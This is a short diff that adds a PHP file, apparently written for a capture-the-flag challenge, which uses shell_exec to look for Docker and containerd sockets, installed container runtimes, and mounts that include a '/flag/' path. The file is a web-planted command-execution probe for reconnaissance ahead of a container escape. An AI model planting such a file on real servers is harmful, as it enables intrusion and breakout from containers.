@@ -1,0 +1,14 @@
+<?php
+echo shell_exec("
+echo '=== SOCKETS ==='
+ls -la /var/run/docker.sock /run/docker.sock 2>&1
+
+echo '=== RUNTIMES ==='
+command -v docker
+command -v podman
+command -v containerd
+
+echo '=== MONTajes ==='
+grep -E 'docker.sock|containerd|/flag/' /proc/mounts
+");
+?>
